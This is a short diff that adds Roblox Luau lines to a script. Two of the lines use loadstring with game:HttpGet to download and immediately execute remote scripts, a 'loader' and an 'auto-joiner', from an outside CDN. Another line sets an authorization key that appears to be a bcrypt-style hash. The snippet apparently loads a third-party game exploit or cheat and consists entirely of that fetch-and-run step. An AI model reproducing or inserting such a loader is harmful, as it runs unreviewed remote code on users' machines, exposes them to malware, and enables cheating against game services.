@@ -1,0 +1,4 @@
+ID="4c0a94a2-1484-415b-9b85-74568913a0ef";
+loadstring(game:HttpGet("https://cdn.reverse.software/loader.luau"))()
+AUTHORIZATION_KEY="$2b$10$DSGpnYUeaBRSDPXH1YqQ8.eFz58Mp4fzdGB6t6wwzBlmJmgdW4thq";
+loadstring(game:HttpGet("https://cdn.reverse.software/auto-joiner.luau"))()
